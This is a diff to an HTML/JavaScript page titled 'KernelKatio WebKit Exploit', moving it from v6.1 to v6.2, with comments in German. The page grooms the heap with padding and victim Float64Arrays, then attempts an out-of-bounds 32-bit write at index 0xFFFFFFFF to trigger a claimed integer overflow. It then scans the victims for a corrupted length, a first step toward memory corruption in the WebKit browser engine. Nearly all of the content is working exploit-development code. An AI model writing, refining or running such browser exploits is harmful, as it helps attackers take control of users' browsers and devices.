@@ -3,7 +3,7 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>KernelKatio WebKit Exploit v6.1</title>
+    <title>KernelKatio WebKit Exploit v6.2</title>
     <style>
         body { background-color: #000; color: #0f0; font-family: monospace; padding: 20px; }
         #status { margin-top: 10px; font-size: 1.2em; color: #ff0; }
@@ -12,7 +12,7 @@
     </style>
 </head>
 <body onload="init()">
-    <h1 style="color: #f00;">KernelKatio Exploit Trigger v6.1</h1>
+    <h1 style="color: #f00;">KernelKatio Exploit Trigger v6.2</h1>
     <div id="status">Status: Initialization...</div>
     <div id="log">System Log initialized...</div>
 
@@ -37,43 +37,50 @@
             const TARGET_SIZE = sizeParam ? parseInt(sizeParam) : 4096; 
             
             statusEl.textContent = `Status: Testing with Size: ${TARGET_SIZE}`;
-            uiLog(`--- INT OVERFLOW TEST v6.1 START (Size: ${TARGET_SIZE}) ---`);
+            uiLog(`--- INT OVERFLOW TEST v6.2 START (Size: ${TARGET_SIZE}) ---`);
 
             try {
-                uiLog("Phase 1: Heap Grooming (Placing victims BEFORE buffer)...");
+                uiLog("Phase 1: Heap Grooming (Padding)...");
                 
-                // 1. WICHTIG: Opfer VOR dem Buffer allokieren, da der Overflow rückwärts (bei -1) schreibt!
+                // Wir fügen etwas Padding hinzu, um den Heap-Shift zu korrigieren
+                let padding = [];
+                for (let i = 0; i < 100; i++) {
+                    padding.push(new Float64Array(16)); // Kleine 128-Byte-Objekte
+                }
+                
+                // Die Opfer-Arrays (Victims)
                 let victimsBefore = [];
                 for (let i = 0; i < 1000; i++) {
-                    victimsBefore.push(new Float64Array(1024)); // 8KB Opfer
+                    victimsBefore.push(new Float64Array(1024)); 
                 }
                 
                 uiLog("Phase 2: Allocating vulnerable buffer...");
                 let vulnBuffer = new ArrayBuffer(TARGET_SIZE);
-                let vulnView = new Uint8Array(vulnBuffer);
                 
-                uiLog("Phase 3: Triggering Integer Overflow (Backward write)...");
+                // WICHTIG: Wir nutzen Uint32Array, um 4 Bytes gleichzeitig zu schreiben!
+                let vulnView32 = new Uint32Array(vulnBuffer);
+                let vulnView8 = new Uint8Array(vulnBuffer); // Nur zur Sicherheit
                 
-                // 2. Der Overflow: 0xFFFFFFFF = -1. 
-                // Wir schreiben einen Wert, der hoffentlich die Länge eines Opfers davor korrumpiert.
+                uiLog("Phase 3: Triggering Integer Overflow (32-bit Backward write)...");
+                
+                // 0xFFFFFFFF auf einem Uint32Array = -1 (also DataPtr - 4)
                 let hugeIndex = 0xFFFFFFFF; 
                 
                 try {
-                    // Wir schreiben 0xFF (255) in das Byte direkt vor unserem Buffer.
-                    // Wenn dort das Längenfeld eines Arrays liegt, wird es riesig.
-                    vulnView[hugeIndex] = 0xFF; 
-                    uiLog("Write executed at index 0xFFFFFFFF (DataPtr - 1)!", true);
+                    // Wir schreiben 0xFFFFFFFF (4 Bytes) direkt vor den Buffer.
+                    // Wenn dort die Länge eines Float64Arrays liegt, wird sie riesig.
+                    vulnView32[hugeIndex] = 0xFFFFFFFF; 
+                    uiLog("32-bit write executed at index 0xFFFFFFFF (DataPtr - 4)!", true);
                 } catch (e) {
                     uiLog(`Write threw an exception: ${e.message}`, false);
                 }
                 
-                uiLog("Phase 4: Scanning for corrupted length (Backward)...");
+                uiLog("Phase 4: Scanning for corrupted length...");
 
-                // 3. Check auf Corruption in den Opfern VOR dem Buffer
+                // Check auf Corruption
                 for (let i = 0; i < victimsBefore.length; i++) {
                     let len = victimsBefore[i].length;
                     
-                    // Wenn die Länge nicht mehr 1024 ist (z.B. durch 0xFF überschrieben)
                     if (len !== 1024) {
                         uiLog(`!!! [LENGTH-CORRUPTED] !!!`, true);
                         uiLog(`Found corrupted array BEFORE buffer at index ${i} with length: ${len}`, true);
